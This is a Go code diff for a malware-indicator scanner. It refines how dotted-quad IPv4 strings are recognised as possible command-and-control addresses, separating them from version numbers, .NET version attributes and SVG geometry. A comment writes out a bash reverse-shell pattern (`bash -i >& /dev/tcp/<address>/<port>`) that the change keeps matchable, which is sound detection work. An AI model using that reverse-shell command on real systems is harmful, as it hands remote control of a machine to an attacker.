@@ -246,14 +246,10 @@ func (m *Matcher) matchLine(s string, skipIPv4 bool) []lineMatch {
 	// isMinifiedLine) where IP-shaped numeric noise is pervasive.
 	if !skipIPv4 {
 		for _, loc := range ipv4Re.FindAllStringIndex(s, -1) {
-			if !ipBoundaryOK(s, loc[0], loc[1]) {
-				continue
-			}
 			// Reject only tokens that were never an address — a literal that a real
 			// C2 could not inhabit. Anything that COULD be a malicious endpoint
 			// (including IPv4-mapped IPv6 like ::ffff:1.2.3.4) is kept for matching.
-			if ipv4InSlashVersion(s, loc[0]) || ipv4InSVGGeometry(s, loc[0]) ||
-				ipv4InVersionConstraint(s, loc[0]) || ipv4InVersionField(s, loc[0]) {
+			if !IPv4IsAddress(s, loc[0], loc[1]) {
 				continue
 			}
 			ipStr := s[loc[0]:loc[1]]
@@ -318,13 +314,23 @@ func isNumBoundary(c byte) bool {
 // "//" — the char before the '/' is '/', not a letter — so it is NOT rejected,
 // and its full URL still matches via the url/domain branches regardless. An
 // IPv4-mapped IPv6 literal ("::ffff:1.2.3.4") is also untouched: it embeds a real
-// address that a real C2 could use, so it stays matchable.
+// address that a real C2 could use, so it stays matchable. So does the address of bash's
+// network paths: `bash -i >& /dev/tcp/<address>/<port>` is a connection.
 func ipv4InSlashVersion(s string, start int) bool {
-	return start >= 2 && s[start-1] == '/' && isASCIILetter(s[start-2])
+	return start >= 2 && s[start-1] == '/' && isASCIILetter(s[start-2]) &&
+		!strings.HasSuffix(s[:start], "/dev/tcp/") && !strings.HasSuffix(s[:start], "/dev/udp/")
 }
 
 func isASCIILetter(c byte) bool {
 	return (c >= 'a' && c <= 'z') || (c >= 'A' && c <= 'Z')
+}
+
+// IPv4IsAddress reports whether the dotted-quad at line[start:end] stands where an address can
+// stand: not in a longer run of numbers, a version, a version constraint or SVG geometry. The
+// matcher and ioc.ExtractIOCs share it, so what no scan would match is not stored as an indicator.
+func IPv4IsAddress(line string, start, end int) bool {
+	return ipBoundaryOK(line, start, end) && !ipv4InSlashVersion(line, start) && !ipv4InSVGGeometry(line, start) &&
+		!ipv4InVersionConstraint(line, start) && !ipv4InVersionField(line, start)
 }
 
 // ipv4InVersionConstraint reports whether the dotted-quad at s[start:] is the version
@@ -859,6 +865,33 @@ func ipv4InVersionField(s string, start int) bool {
 	}
 	word := strings.ToLower(s[k:j])
 	return strings.HasSuffix(word, "version") || versionFieldSuffixed[word]
+}
+
+// IPv4InVersionCall reports whether the dotted-quad at line[start:] is the argument of a call that names a
+// version in .NET: [assembly: AssemblyVersion("12.3.5.68")], new Version("1.2.3.4"). Only ioc.ExtractIOCs
+// asks: there it is no reason to call the address malicious. The matcher does not, since anybody can write
+// such a call around an address that is known to be malicious.
+func IPv4InVersionCall(line string, start int) bool {
+	i := start
+	for i > 0 && strings.IndexByte(`"' `+"\t", line[i-1]) >= 0 {
+		i--
+	}
+	if i == 0 || line[i-1] != '(' {
+		return false
+	}
+	i--
+	k := i
+	for k > 0 && isASCIILetter(line[k-1]) {
+		k--
+	}
+	return versionCalls[line[k:i]]
+}
+
+// versionCalls are the .NET attributes and the type that take a version. Not every call that ends in
+// Version: getVersion("1.2.3.4") can ask that host for one.
+var versionCalls = map[string]bool{
+	"AssemblyVersion": true, "AssemblyFileVersion": true, "AssemblyInformationalVersion": true,
+	"AssemblyVersionAttribute": true, "AssemblyFileVersionAttribute": true, "Version": true,
 }
 
 // versionFieldSuffixed are version-valued field names that do not end in "version".
